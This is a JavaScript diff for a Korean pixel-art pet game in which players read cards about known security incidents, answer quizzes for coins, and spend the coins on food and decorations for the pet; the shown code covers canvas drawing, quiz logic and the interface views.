+sea:{draw(R,W,h){R(0,0,W,h,'#9fe0f5');R(W*.72,h*.14,12,12,'#fff3b0');R(W*.72+2,h*.14-1,8,14,'#fff3b0');[[.1,.2],[.42,.12],[.86,.34]].forEach(([a,b])=>{R(W*a,h*b,18,4,'#ffffff');R(W*a+4,h*b-3,9,3,'#ffffff')});const y=Math.round(h*.6);R(0,y,W,h-y,'#3fa7d6');for(let i=0;i<W*(h-y)/60;i++)R(rnd(i)*W,y+2+rnd(i+.4)*(h-y-3),5,1,'#8fd6ef')}},
+night:{draw(R,W,h){R(0,0,W,h,'#25265c');R(0,h*.55,W,h*.45+1,'#3a3478');for(let i=0;i<W*h/130;i++){const x=rnd(i)*W,y=rnd(i+.3)*h;R(x,y,1,1,'#fff');if(i%6===0){R(x-1,y,3,1,'#ffe9a0');R(x,y-1,1,3,'#ffe9a0')}}const x=W*.76,y=h*.16;for(let j=-8;j<9;j++)for(let i=-8;i<9;i++)if(i*i+j*j<68&&(i-4)**2+(j+3)**2>46)R(x+i,y+j+6,1,1,'#ffe9a0')}},
+snow:{draw(R,W,h){R(0,0,W,h,'#3f5ba6');R(0,h*.45,W,h*.55+1,'#4f6cb8');const y=Math.round(h*.72);for(let x=0;x<W;x++){const t=Math.round(y+Math.sin(x/11)*3+Math.sin(x/5)*1.2);R(x,t,1,h-t,'#eef4ff')}for(let i=0;i<W*h/45;i++){const a=rnd(i)*W,b=rnd(i+.3)*h*.8;R(a,b,1,1,'#ffffff');if(i%5===0){R(a-1,b,3,1,'#dfe9ff');R(a,b-1,1,3,'#dfe9ff')}}}},
+server:{draw(R,W,h){R(0,0,W,h,'#1b2338');for(let i=3;i<W;i+=26){R(i,h*.1,22,h,'#2c3856');R(i+1,h*.1+1,20,h,'#222c46');for(let j=Math.round(h*.1)+4,k=0;j<h-3;j+=6,k++){R(i+3,j,16,4,'#35436a');R(i+4,j+1,6,1,'#4d5f92');R(i+13,j+1,2,2,rnd(i+k)>.3?'#4fe08f':'#ffb52e');R(i+16,j+1,2,2,rnd(i*k+.7)>.2?'#47b4ff':'#ff5f6b')}}}},
+code:{draw(R,W,h){R(0,0,W,h,'#07150f');for(let i=1;i<W;i+=5){const L=h*(.25+rnd(i)*.7),o=rnd(i+.5)*h*.5;for(let j=0;j<L;j+=5){const y=o+j;if(y>h-5)break;const c=j+5>=L?'#d8ffe6':['#1f7a48','#2fb56a','#49e08a'][Math.min(2,Math.floor(j/L*3))];for(let q=0;q<9;q++)if(rnd(i*7+j*3+q)>.45)R(i+q%3,y+Math.floor(q/3),1,1,c)}}}},
+rug:{size:[70,18],draw:g=>g.ell(34.5,8.5,34,8,'#ff9fb2').ell(34.5,8.5,28,6.2,'#fff1dc').ell(34.5,8.5,21,4.4,'#ff9fb2')},
+light:{size:[64,16],draw(g){bulbs((x,y,w,h,c)=>g.rect(x,y,w,h,c),64,1)}},
+ball:{size:[18,18],draw:g=>g.ell(8.5,8.5,8,8,'#fff').ell(4,8.5,3.5,7,'#ef5b52',1).ell(13,8.5,3.5,7,'#39a8f0',1).rect(8,1,2,2,'#ffcf3f')},
+tree:{size:[28,44],draw(g){for(let t=0;t<3;t++){const top=3+t*10,h=14;for(let j=0;j<h;j++){const w=Math.round(2+j*(.55+t*.12));g.rect(14-w,top+j,w*2,1,j%5===4?'#2e8a4c':'#3fae5e')}}g.rect(11,37,6,3,'#8a5a3c').rect(8,40,12,4,'#e23b3b').rect(8,41,12,1,'#ffcf3f');g.spr(11,0,['..#..','.###.','#####','.#.#.'],{'#':'#ffd94f'});[[10,9,'#ff5f6b'],[17,13,'#47b4ff'],[8,20,'#ffd94f'],[19,22,'#ff5f6b'],[13,27,'#fff'],[6,32,'#47b4ff'],[21,33,'#ffd94f'],[14,17,'#fff']].forEach(([x,y,c])=>g.rect(x,y,2,2,c))}},
+rack:{size:[20,28],draw(g){g.rect(1,1,18,26,'#3b4668').rect(2,2,16,24,'#262f4b');for(let i=0;i<4;i++)g.rect(4,4+i*6,12,4,'#4b5a86').rect(5,5+i*6,5,1,'#8fa0d0').rect(12,5+i*6,1,2,'#4fe08f').rect(14,5+i*6,1,2,i===2?'#ffb52e':'#47b4ff')}}};
+function bulbs(R,W,y){for(let x=0;x<W;x++)R(x,Math.round(y+Math.abs(Math.sin(x/16*Math.PI/2))*5),1,1,'#9a7fa0');for(let x=4,i=0;x<W;x+=10,i++){const q=Math.round(y+Math.abs(Math.sin(x/16*Math.PI/2))*5);R(x-1,q+1,3,1,'#9a7fa0');R(x-1,q+2,3,4,['#ffcf3f','#ff7f8f','#6fe0b0','#7fb8ff'][i%4]);R(x,q+2,1,2,'#fff')}}
+const on=()=>{const w={...state.wear};if(st.tr)w[Game.ITEMS[st.tr].slot]=st.tr;return w};
+/* ---------- 방 ---------- */
+const bg=$('bg'),B=bg.getContext('2d');
+let S=4,W=0,H=0,fl=0,still;
+const paper=R=>{const w=on().wall;if(w){ART[w].draw(R,W,fl);R(0,fl-7,W,7,'#f7ead2');R(0,fl-8,W,1,K)}};
+function rnd(n){const v=Math.sin(n*127.1)*43758.5;return v-Math.floor(v)}
+function room(){const r=$('room').getBoundingClientRect(),small=r.height<320;S=small?r.height/72:Math.max(3,Math.round(Math.min(r.width/92,r.height/128)*2)/2);
+ W=Math.ceil(r.width/S);H=Math.ceil(r.height/S);fl=small?H-22:Math.round(H*.6);still=document.createElement('canvas');still.width=W;still.height=H;const x=still.getContext('2d'),R=(a,b,w,h,c)=>{x.fillStyle=c;x.fillRect(Math.round(a),Math.round(b),Math.round(w),Math.round(h))},
+ put=(w,h,f,X,Y)=>{const g=G(w,h);f(g);g.line(K).to(x,Math.round(X),Math.round(Y))},cx=W/2,lx=Math.max(-14,cx-32-Math.min(60,W*.2)-14),rx=Math.min(W-34,cx+30+Math.min(40,W*.1));
+ const id=pid();if(id==='ham'){R(0,0,W,H,'#6fc3b2');for(let i=0;i<W;i+=16)R(i,0,8,fl,'#7bccbb');R(0,fl-9,W,9,'#f7ead2');R(0,fl-10,W,1,K);
+  paper(R);R(0,fl,W,H,'#e8b57a');for(let i=0;i<W*H/34;i++){const a=rnd(i)*W,b=fl+3+rnd(i+.5)*(H-fl);R(a,b,4,1,i%2?'#f6d3a0':'#cf9658');R(a+1,b+1,3,1,i%2?'#f6d3a0':'#cf9658')}R(0,fl,W,1,K);
+  put(52,56,g=>{g.ell(25.5,25,25,25,'#f5705f').ell(25.5,25,21,21,'#4f9c8e');for(let k=0;k<12;k++){const t=k*Math.PI/6;for(let q=0;q<22;q++)g.dot(25.5+Math.cos(t)*q,25+Math.sin(t)*q,'#f7ead2')}g.ell(25.5,25,4,4,'#ffc83d').rect(12,51,28,4,'#f5705f')},lx-12,fl-46);
+  put(30,60,g=>{g.rect(14,18,3,30,'#4c9a4c').ell(8,34,6,3,'#5cb35a').ell(22,30,6,3,'#5cb35a');for(let k=0;k<10;k++){const t=k*Math.PI/5;g.ell(14.5+Math.cos(t)*9,13+Math.sin(t)*9,4,4,'#ffc83d')}g.ell(14.5,13,6,6,['#7a4a2c','#5f3820']).rect(6,46,18,3,'#f5705f').rect(8,49,14,10,'#e05a4b')},rx,fl-50)}
+ else if(id==='gui'){R(0,0,W,H,'#7d86d8');for(let j=0;j<fl;j+=14)for(let i=(j/14%2)*9;i<W;i+=18){R(i+2,j+3,2,2,'#98a0ea');R(i+1,j+4,4,1,'#98a0ea')}R(0,fl-7,W,7,'#f3efff');R(0,fl-8,W,1,K);
+  paper(R);R(0,fl,W,H,'#efcf6c');for(let i=0;i<W*H/26;i++){const a=rnd(i)*W,b=fl+2+rnd(i+.5)*(H-fl),q=i%3;for(let k=0;k<6;k++)R(a+k,b+(q?k*.5:-k*.4),1,1,['#d8ac42','#f9e49a','#c79a35'][q])}R(0,fl,W,1,K);
+  put(56,50,g=>{g.rect(6,20,44,29,'#c98552');for(let j=26;j<49;j+=6)g.rect(6,j,44,1,'#a86a3d');for(let k=0;k<20;k++)g.rect(27.5-k*1.4,k,k*2.8+2,1,k%5>3?'#c2483a':'#e0604d');g.ell(27.5,40,11,12,'#4a2c2c').rect(17,40,22,9,'#4a2c2c')},lx-14,fl-40);
+  put(34,44,g=>{for(let k=0;k<110;k++)for(let q=0;q<15;q++)g.dot(16+(rnd(k)-.5)*22+(rnd(k+.3)-.5)*q*.8,6+rnd(k+.7)*12+q,['#f6de8a','#d8ac42','#8fbf5a'][k%3]);for(let i=3;i<32;i+=7)g.rect(i,16,2,20,'#b5764a');g.rect(2,34,30,4,'#b5764a')},rx-2,fl-42)}
+ else{R(0,0,W,H,'#43346f');for(let k=5;k>0;k--){x.fillStyle=['','#8a5a7d','#75508a','#654783','#573f7c','#4c3975'][k];for(let j=0;j<fl;j++){const w=(j*.55+10)*(.5+k*.22);x.fillRect(Math.round(cx-w),j,Math.round(w*2),1)}}
+  for(let i=0;i<W*.35;i++)R(rnd(i)*W,rnd(i+.4)*fl*.7,1,1,'#cdb8f5');[[.0,30],[.3,22],[.62,34],[.9,26]].forEach(([p,h])=>{for(let j=0;j<h;j++)R(W*p-j*.2-8,fl-h+j,26+j*.6,1,'#5a3a66')});
+  paper(R);R(0,fl,W,H,'#e9b26e');for(let i=0;i<(H-fl)/7;i++)for(let a=0;a<W;a++)R(a,fl+6+i*8+Math.sin(a/9+i*2)*1.6,1,1,'#d1934f');R(0,fl,W,1,K);
+  put(36,58,g=>g.ell(17,14,7,12,['#4fae7d','#37906a']).rect(10,14,15,43,'#4fae7d').rect(21,14,4,43,'#37906a').rect(1,20,6,15,'#4fae7d').rect(1,31,11,6,'#37906a').rect(28,14,6,14,'#4fae7d').rect(23,25,11,6,'#37906a').spr(14,0,['.pp.','pppp','.pp.'],{p:'#ff8fa0'}).spr(13,20,['w.....','....w.','......','w.....','....w.','......','w.....','....w.'],{w:'#d5f5dd'}),lx,fl-46);
+  put(48,34,g=>g.ell(23,20,22,18,['#9a7a92','#7c5f78','#b797ad']).rect(0,33,48,1,0).ell(21,28,11,12,'#3a2546'),rx-6,fl-24);
+  R(cx-1,0,2,small?0:8,K);if(!small)put(26,12,g=>{for(let j=0;j<9;j++)g.rect(12-j-1,1+j,2+j*2+1,1,'#f5705f');g.rect(7,10,12,2,'#fff0a8')},cx-13,7)}
+ const o=on(),fur=(k,X,Y)=>{if(!o[k])return;const i=ART[o[k]];put(i.size[0],i.size[1],i.draw,X,Y)};fur('rug',cx-35,small?fl+3:fl+12);if(o.light)bulbs(R,W,small?1:Math.round(86/S)+2);if(!small){fur('ball',3,fl+28);fur('rack',W-23,fl+16);W<140?fur('tree',0,fl-22):fur('tree',Math.min(cx+24,W-(o.rack?52:30)),fl-8)}
+ if(matchMedia('(prefers-color-scheme:dark)').matches)R(0,0,W,H,'rgba(18,12,60,.42)');
+ bg.width=W;bg.height=H;const py=petY();Object.assign($('pet').style,{width:64*S+'px',height:62*S+'px',top:py*S+'px'});$('say').style.bottom=(H-py+3)*S+'px';draw()}
+const petY=()=>H<90?H-66:fl-40;
+
+let mood='',until=0,tick=0,eat=null,hop=0;const calm=matchMedia('(prefers-reduced-motion:reduce)').matches;
+function act(m,ms,jump){mood=m;until=Date.now()+ms;hop=jump&&!calm?6:0;draw()}
+function draw(){if(!still)return;B.clearRect(0,0,W,H);B.drawImage(still,0,0);let m=mood;if(Date.now()>until){m=mood='';eat=null}
+ if(!m)m=!calm&&tick%26===0?'shut':state.full<2?'up':state.full>4?'joy':'open';
+ const f=calm?1:(tick>>1)%2,X=Math.round(W/2-32),y=petY(),up=hop?[0,2,5,7,6,3][hop%6]:0;
+ B.fillStyle='rgba(40,20,40,.28)';B.fillRect(X+10+up/2,y+59,44-up,3);B.fillRect(X+14+up/2,y+62,36-up,1);
+ pet(pid(),m,f,on()).to(B,X,y-up+(calm||hop||tick%10<5?0:1));
+ if(eat){const g=food(eat),left=(until-Date.now())/2200;for(let q=0;q<256;q++)if(g.a[q]&&q%16<16*left){B.fillStyle=g.a[q];B.fillRect(X+24+q%16,y+38+(q>>4),1,1)}}
+ if(hop)hop--}
+setInterval(()=>{tick++;if(calm&&!mood)return;draw()},120);
+const pop=t=>{const e=document.createElement('span');e.className='pop px';e.textContent=t;$('room').append(e);setTimeout(()=>e.remove(),1300)};
+const speak=t=>$('say').textContent=t;
+
+/* ---------- 화면 ---------- */
+const NEWS_LEFT = () => CARDS.length - state.day.results.length;
+const LV = ['', '기본', '응용', '실전'];
+const E = s => String(s).replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c]));
+const link = (u, t, cls = '') => `<a class="${cls}" href="${E(u)}" target="_blank" rel="noopener noreferrer">${E(t)}</a>`;
+const CLOSE = '<button class="x box" data-close aria-label="닫기">✕</button>';
+const nowrapCve = s => s.replace(/CVE-\d{4}-\d+/g, '<span class="nb">$&</span>');
+
+function hud() {
+  const p = PETS[pid()];
+  document.documentElement.style.setProperty('--acc', p.acc);
+  $('nm').textContent = p.name;
+  $('coin').textContent = state.coin + ' 코인';
+  $('hp').setAttribute('aria-label', `배부름 5칸 중 ${state.full}칸`);
+  $('hp').innerHTML = [0, 1, 2, 3, 4].map(k => ['.##.##.', '#######', '#######', '.#####.', '..###..', '...#...']
+    .map((r, y) => [...r].map((c, x) => c === '#' ? `<rect x="${k * 24 + x * 3}" y="${y * 3}" width="3.1" height="3.1" fill="${k < state.full ? '#f0506a' : '#b9b0cc'}"/>` : '').join('')).join('')).join('');
+  const n = NEWS_LEFT();
+  $('left').textContent = n ? `카드 ${n}장` : '다 읽음';
+}
+
+function idle() {
+  const p = PETS[pid()];
+  speak(state.full >= Game.MAX_FULL ? '배불러! 오늘도 똑똑해졌다'
+    : state.full < 2 ? p.hi
+    : state.coin >= 20 ? '코인 있다! 밥 줘 밥!'
+    : NEWS_LEFT() ? '오늘 사건 읽어 줘!' : '내일 또 같이 읽자');
+}
+
+/* 퀴즈 하나를 고르는 상태: st.q = [카드 번호, 0 기본 / 1 도전] */
+const quizOf = ([i, lv]) => CARDS[i].quiz[lv];
+function startQuiz(q) {
+  st.q = q; st.ans = []; st.hint = false; st.got = 0;
+  const key = `${q[0]}-${q[1]}`;
+  st.done = !st.rev && key in state.day.done ? state.day.done[key] : null;   // 이미 푼 문제면 결과만 보여 준다
+  st.again = st.done !== null;
+  if (st.again) st.ans = quizOf(q).answer.slice();
+}
+function choose(o) {
+  const z = quizOf(st.q);
+  if (z.type === 'pick' || z.type === 'log') st.ans = [o];
+  else {
+    const at = st.ans.indexOf(o);
+    if (z.type === 'order') at < 0 ? st.ans.push(o) : st.ans.splice(at, 1);
+    else if (at >= 0) st.ans[at] = null;
+    else for (let k = 0; k < z.answer.length; k++) if (st.ans[k] == null) { st.ans[k] = o; break; }
+  }
+}
+const ready = () => st.ans.filter(v => v != null).length === quizOf(st.q).answer.length;
+function check() {
+  if (st.done !== null || !ready()) return;
+  const z = quizOf(st.q), ok = Game.grade(z, st.ans);
+  st.done = ok;
+  st.got = st.rev ? Game.review(state, ok) : Game.record(state, st.q[0], st.q[1], z, ok, st.hint);
+  save();
+  if (ok) { if (st.got) pop(`+${st.got} 코인`); act('joy', 1600, 1); speak(z.level > 2 && !st.rev ? '우와, 실전 문제를 풀었어!' : '정답! 역시!'); }
+  else { act('up', 1800); speak('괜찮아, 이제 알았잖아'); }
+}
+function nextCard() {
+  state.day.at = Math.min(CARDS.length, state.day.at + 1);
+  st.phase = 'read'; st.lv = 0; st.term = null;
+  if (state.day.at === CARDS.length) {
+    const b = Game.bonus(state, CARDS.length);
+    if (b) { pop(`보너스 +${b} 코인`); act('joy', 1800, 1); }
+  }
+  save(); idle();
+}
+
+function quizView() {
+  const z = quizOf(st.q), d = st.done !== null, A = st.ans, seq = z.type === 'order', bl = z.type === 'blank', one = !seq && !bl;
+  const idx = d && seq ? z.answer : z.options.map((_, i) => i);
+  const opts = idx.map(i => {
+    const at = A.indexOf(i), sel = at >= 0, right = seq ? z.answer.indexOf(i) === at : z.answer.includes(i);
+    const cls = d ? (right ? 'ok' : (seq || sel) ? 'no' : '') : '';
+    const note = !d ? '' : seq ? (right ? '' : ` (내 답 ${at + 1}번)`) : right ? ' (정답)' : sel ? ' (내 답)' : '';
+    const num = seq ? `<i>${d ? z.answer.indexOf(i) + 1 : sel ? at + 1 : ''}</i>` : '';
+    return `<button data-o="${i}" ${d ? 'disabled' : `aria-pressed="${sel}"`} class="${cls}">${num}<span>${E(z.options[i])}${note}</span></button>`;
+  }).join('');
+  const text = bl ? `<div class="fill">${E(z.text).split('\n').map(l => `<p>${l.replace(/\{(\d)\}/g, (_, k) => {
+    const v = A[k];
+    if (v == null) return `<span class="slot" role="img" aria-label="빈칸 ${+k + 1}"></span>`;
+    return `<button class="slot ${d ? (v === z.answer[k] ? 'ok' : 'no') : ''}" data-r="${k}" ${d ? 'disabled' : `aria-label="${E(z.options[v])} 빼기"`}>${E(z.options[v])}</button>`;
+  })}</p>`).join('')}</div>` : '';
+  const tip = { blank: '아래 단어를 눌러 빈칸을 채워요.', order: '먼저 일어나는 것부터 차례로 눌러요. 다시 누르면 취소돼요.' }[z.type];
+  const reward = st.rev ? Game.REVIEW : Game.prize(z, st.hint);
+  let html = `<div class="lv px"><span class="kind">${st.rev ? '다시 풀기' : LV[z.level]}</span><span role="img" aria-label="난이도 3단계 중 ${z.level}단계">${'★'.repeat(z.level)}${'☆'.repeat(3 - z.level)}</span><span>${reward}코인</span></div>
+    <h2 tabindex="-1">${E(z.question)}</h2>${!d && tip ? `<p class="src">${tip}</p>` : ''}${text}`;
+  html += bl && d ? (st.done ? '' : `<p class="fix"><b>정답:</b> ${z.answer.map(i => E(z.options[i])).join(', ')}</p>`)
+    : `<div class="opts ${bl ? 'chips' : ''} ${z.type === 'log' ? 'log' : ''} ${seq ? 'seq' : ''}">${opts}</div>`;
+  if (d) {
+    const head = st.again ? '이미 푼 문제예요' : st.done ? `맞았어요! ${st.got}코인` : '아쉬워요';
+    const why = !st.done && one && z.why_wrong && !st.again ? `<p>${E(z.why_wrong[A[0]])}</p>` : '';
+    html += `<div class="res ${st.done ? 'ok' : 'no'}" role="status"><b>${head}</b>${why}<p>${E(z.explain)}</p></div>${link(CARDS[st.q[0]].url, '원문 보기', 'orig')}${after()}`;
+  } else {
+    html += `${st.hint ? `<p class="def"><b>힌트</b>${E(z.hint)}</p>` : ''}<button class="go px" data-check ${ready() ? '' : 'disabled'}>정답 확인</button>
+      <div class="sub">${st.hint || st.rev ? '' : '<button class="orig" data-hint>힌트 보기 (코인 절반)</button>'}${st.rev || st.lv ? '' : '<button class="orig" data-back>카드 다시 읽기</button>'}${!st.rev && st.lv ? '<button class="orig" data-next>건너뛰기</button>' : ''}</div>`;
+  }
+  return html;
+}
+function after() {
+  if (st.rev) return `<button class="go px" data-revnext>${state.day.wrong.length ? '계속하기' : '결과 보기'}</button>`;
+  const i = state.day.at, nx = i < CARDS.length - 2 ? '다음 카드' : i < CARDS.length - 1 ? '오늘의 용어 보기' : '결과 보기', c = CARDS[i].quiz[1];
+  if (st.lv || !c) return `<button class="go px" data-next>${nx}</button>`;
+  return `<button class="go px" data-hard>${LV[c.level]} 문제 도전 ${'★'.repeat(c.level)} ${c.level * 10}코인</button><button class="go px plain" data-next>${nx}</button>`;
+}
+
+const VIEWS = {
+  pets: () => `<div class="bar"><h2 tabindex="-1" style="flex:1">누구랑 살까요?</h2>${state.pet ? CLOSE : ''}</div>
+    <p>유명한 보안 사고를 읽고 퀴즈를 맞히면 코인을 받아요. 코인으로 밥을 주고 꾸며 줘요.</p>
+    <div class="list">${Game.PETS.map(k => { const p = PETS[k]; return `<button data-pet="${k}" aria-pressed="${k === pid()}"><canvas data-draw="${k}"></canvas><div><b>${p.kind} ${p.name}</b><span>${p.desc}</span></div></button>`; }).join('')}</div>
+    <button class="go px" data-start>${state.pet && state.pet === st.pick ? '이대로 둘게요' : PETS[st.pick].name + ' 데려가기'}</button>
+    ${state.pet ? '<p class="hint">친구를 바꿔도 코인과 꾸미기 물건은 그대로예요.</p>' : ''}
+    <details class="lic"><summary>자료 이용 조건</summary><ul>${DATA.cases.flatMap(c => [...c.news, c.term]).filter((n, i, a) => a.findIndex(x => x.url === n.url) === i).map(n => `<li>${link(n.url, n.source_name || n.source.split(',')[0])}${n.license ? ', ' + (n.license.url ? link(n.license.url, n.license.text) : E(n.license.text)) : ''}</li>`).join('')}</ul></details>`,
+
+  food: () => {
+    const p = PETS[state.pet], foods = Game.PET_FOODS[state.pet], cheap = Math.min(...foods.map(f => Game.FOODS[f].price));
+    const msg = state.full >= Game.MAX_FULL ? '배가 빵빵해요. 내일 또 주세요.' : state.coin < cheap ? `코인이 모자라요. 퀴즈를 맞히면 10~30코인을 받아요.` : `지금 ${state.coin}코인 있어요.`;
+    return `<div class="bar"><h2 tabindex="-1" style="flex:1">${p.name} 밥 주기</h2>${CLOSE}</div><p>${msg}</p>
+      <div class="list">${foods.map(k => { const f = Game.FOODS[k]; return `<button data-food="${k}" ${state.coin < f.price || state.full >= Game.MAX_FULL ? 'disabled' : ''}><canvas class="f" data-fd="${k}"></canvas><div><b>${f.name}</b><span>${f.price}코인, 배부름 ${f.fill}칸</span></div></button>`; }).join('')}</div>
+      ${state.coin < cheap && NEWS_LEFT() && state.full < Game.MAX_FULL ? '<button class="go px" data-v="news">사건 읽으러 가기</button>' : ''}`;
+  },
+
+  shop: () => {
+    const t = st.tr && Game.ITEMS[st.tr], lack = t ? t.price - state.coin : 0, w = on();
+    const items = Object.entries(Game.ITEMS).filter(([k, v]) => v.type === st.tab && (Game.onSale(k, MONTH) || state.own.includes(k)));
+    return `<div class="bar"><h2 tabindex="-1" style="flex:1">꾸미기</h2>${CLOSE}</div>
+      <div class="tabs px">${['옷', '배경지', '가구'].map(x => `<button data-tab="${x}" aria-pressed="${x === st.tab}">${x}</button>`).join('')}</div>
+      <div class="tiles">${items.map(([k, v]) => { const own = state.own.includes(k), use = w[v.slot] === k;
+        return `<button data-item="${k}" aria-pressed="${use}">${v.month ? `<em>${v.month}월 한정</em>` : ''}<canvas data-it="${k}"></canvas><b>${v.name}</b><span>${own ? (use ? '사용 중' : '가지고 있음') : v.price + '코인'}</span></button>`; }).join('')}</div>
+      ${t ? `<div class="buy"><button class="go px" data-buy ${lack > 0 ? 'disabled' : ''}>${lack > 0 ? `${lack}코인 더 필요해요` : `${t.name} 사기, ${t.price}코인`}</button></div>`
+          : '<p class="hint">누르면 미리 볼 수 있어요. 산 물건은 다시 누르면 벗거나 치워요.</p>'}`;
+  },
+
+  news: () => {
+    const R = state.day.results, at = state.day.at;
+    const bar = `<div class="bar"><div class="pips" role="img" aria-label="${CARDS.length}개 중 ${R.length}개 완료">${CARDS.map((_, i) => `<i class="${i < R.length ? (R[i] ? 'ok' : 'no') : i === at ? 'cur' : ''}"></i>`).join('')}</div>${CLOSE}</div>`;
+    if (st.rev && st.q) return bar + quizView();
+    if (at >= CARDS.length) {
+      const g = R.filter(Boolean).length, w = state.day.wrong.length;
+      const more = HEADS.length ? `<h3 class="more">요즘 보안 소식</h3><ul class="heads">${HEADS.map(h => `<li>${link(h.url, h.title)}<span>${E(h.source)}</span></li>`).join('')}</ul>` : '';
+      return bar + `<h2 tabindex="-1">오늘의 사건 끝!</h2><p class="src">${E(CASE.name)}</p><p style="margin-top:10px">기본 문제 ${CARDS.length}개 중 ${g}개를 한 번에 맞혔어요.${state.day.bonus ? ' 전부 맞혀서 20코인을 더 받았어요.' : ''} 지금 ${state.coin}코인 있어요.</p>
+        ${w ? `<button class="go px" data-rev>틀린 문제 ${w}개 다시 풀기</button><p class="hint">다시 풀어서 맞히면 문제마다 5코인을 받아요.</p>` : ''}<button class="go px ${w ? 'plain' : ''}" data-v="food">${PETS[state.pet].name} 밥 주기</button>${more}`;
+    }
+    const n = CARDS[at];
+    if (st.phase === 'quiz') return bar + quizView();
+    const points = n.points.map(l => {
+      const open = st.term && l.includes(`[${st.term}]`);
+      const body = nowrapCve(E(l)).replace(/\[(.+?)\]/g, (_, t) => `<button class="term" data-t="${t}" aria-expanded="${st.term === t}">${t}</button>`);
+      return `<li>${body}${open ? `<div class="def"><b>${E(st.term)}</b>${E(n.terms[st.term])}</div>` : ''}</li>`;
+    }).join('');
+    return bar + `<span class="kind px">${E(n.kind)}</span><h2 tabindex="-1">${nowrapCve(E(n.title))}</h2>
+      <p class="src">${E(n.source)}${n.title_en ? `<q lang="en">${E(n.title_en)}</q>` : ''}</p><ul class="sum">${points}</ul>
+      ${link(n.url, '원문 보기', 'orig')}<button class="go px" data-quiz>퀴즈 풀기</button>`;
+  },
+};
+
+function paint(focus = true) {
+  const P = $('panel');
+  P.innerHTML = VIEWS[st.view]();
+  P.querySelectorAll('[data-draw]').forEach(c => cv(pet(c.dataset.draw), c));
+  P.querySelectorAll('[data-fd]').forEach(c => cv(food(c.dataset.fd), c));
+  P.querySelectorAll('[data-it]').forEach(c => drawItem(c, c.dataset.it));
+  hud();
+  if (focus) { P.scrollTop = 0; P.querySelector('h2').focus({ preventScroll: true }); }
+}
+// 상점 칸 그림: 옷은 펫이 입은 모습, 배경지는 축소판, 가구는 그 물건만
+function drawItem(c, k) {
+  const v = Game.ITEMS[k], a = ART[k];
+  if (v.type === '옷') return cv(pet(pid(), 'open', 0, { [v.slot]: k }), c);
+  if (v.type === '배경지') {
+    c.width = 64; c.height = 48; const x = c.getContext('2d');
+    return a.draw((l, t, w, h, q) => { x.fillStyle = q; x.fillRect(Math.round(l), Math.round(t), Math.round(w), Math.round(h)); }, 64, 48);
+  }
+  const g = G(a.size[0] + 2, a.size[1] + 2), q = G(...a.size);
+  a.draw(q); q.a.forEach((v, n) => v && g.dot(n % q.w + 1, (n / q.w | 0) + 1, v));
+  cv(g.line(K), c);
+}
+function refocus(sel) { $('panel').querySelector(sel)?.focus({ preventScroll: true }); }
+function open(v) { if (st.tr) { st.tr = null; room(); } st.view = v; const was = $('app').classList.contains('open'); $('app').classList.add('open'); if (!was) room(); paint(); }
+function close() { st.tr = null; $('app').classList.remove('open'); room(); $('dock').querySelector('[data-v=news]').focus({ preventScroll: true }); }
+const wide = () => innerWidth >= 900;
+
+/* ---------- 누르기 ---------- */
+document.addEventListener('click', e => {
+  const b = e.target.closest('button');
+  if (!b || !b.closest('#app')) return;
+  const d = b.dataset;
+  if (b.id === 'pet') { act('joy', 1000, 1); speak({ ham: '헤헤, 간지러워!', gui: '뿌이이잉!', gek: '따뜻해…' }[pid()]); }
+  else if (d.v) open(d.v);
+  else if ('close' in d) close();
+  else if (d.pet) { st.pick = d.pet; if (state.pet) { state.pet = d.pet; save(); } room(); paint(false); refocus(`[data-pet=${d.pet}]`); idle(); act('joy', 900, 1); }
+  else if ('start' in d) { state.pet = st.pick; save(); idle(); if (wide()) open('news'); else { st.view = 'news'; close(); } }
+  else if (d.t) { st.term = st.term === d.t ? null : d.t; paint(false); refocus(`[data-t="${d.t}"]`); }
+  else if ('quiz' in d) { st.phase = 'quiz'; st.term = null; st.lv = 0; startQuiz([state.day.at, 0]); paint(); }
+  else if ('hard' in d) { st.lv = 1; startQuiz([state.day.at, 1]); paint(); }
+  else if ('hint' in d) { st.hint = true; paint(false); refocus('[data-check]'); }
+  else if ('back' in d) { st.phase = 'read'; paint(); }
+  else if (d.o) { choose(+d.o); paint(false); refocus(`[data-o="${d.o}"]`); }
+  else if (d.r) { st.ans[+d.r] = null; paint(false); }
+  else if ('check' in d) { check(); paint(false); $('panel').querySelector('.res')?.scrollIntoView({ block: 'nearest', behavior: calm ? 'auto' : 'smooth' }); refocus('.go'); }
+  else if ('next' in d) { nextCard(); paint(); }
+  else if ('rev' in d) { st.rev = true; startQuiz(state.day.wrong[0]); paint(); }
+  else if ('revnext' in d) { if (state.day.wrong.length) startQuiz(state.day.wrong[0]); else st.rev = false; paint(); }
+  else if (d.food) { if (Game.feed(state, d.food)) { save(); eat = d.food; act('eat', 2200); speak(PETS[state.pet].yum); setTimeout(() => { act('joy', 900, 1); idle(); }, 2300); paint(); } }
+  else if (d.tab) { st.tab = d.tab; st.tr = null; room(); paint(false); refocus(`[data-tab="${d.tab}"]`); }
+  else if (d.item) {
+    const k = d.item, v = Game.ITEMS[k];
+    if (state.own.includes(k)) { st.tr = null; Game.toggle(state, k); save(); }
+    else { st.tr = st.tr === k ? null : k; if (st.tr) speak(state.coin < v.price ? '갖고 싶다…' : '이거 나 사 줄 거야?'); }
+    room(); paint(false); refocus(`[data-item="${k}"]`);
+  }
+  else if ('buy' in d) {
+    const k = st.tr;
+    if (k && Game.buy(state, k, MONTH)) { save(); st.tr = null; room(); paint(false); act('joy', 1800, 1); speak(Game.ITEMS[k].type === '옷' ? '나 어때? 예쁘지!' : '우리 집 최고야!'); refocus(`[data-item="${k}"]`); }
+  }
+});
+
+/* ---------- 시작 ---------- */
+document.querySelectorAll('#dock canvas').forEach((c, i) => {
+  if (i === 0) cv(food('news'), c);
+  else if (i === 1) cv(food('pap'), c);
+  else if (i === 2) cv(G(16, 16).spr(1, 2, ['..bbb..bbb..', '.bbbbwwbbbb.', 'bbbbbbbbbbbb', 'bb.bbbbbb.bb', '...bbbbbb...', '...byyyyb...', '...bbbbbb...', '...byyyyb...', '...bbbbbb...', '...bbbbbb...'], { b: '#2f8fe8', w: '#fff', y: '#ffd94f' }).line(K), c);
+  else cv(G(16, 16).ell(7.5, 10.5, 4.5, 3.5, '#f0506a').two(2.5, 6.5, 1.6, 2.1, '#f0506a').two(5.7, 3.5, 1.6, 2.3, '#f0506a'), c);
+});
+addEventListener('resize', room);
+matchMedia('(prefers-color-scheme:dark)').addEventListener('change', room);
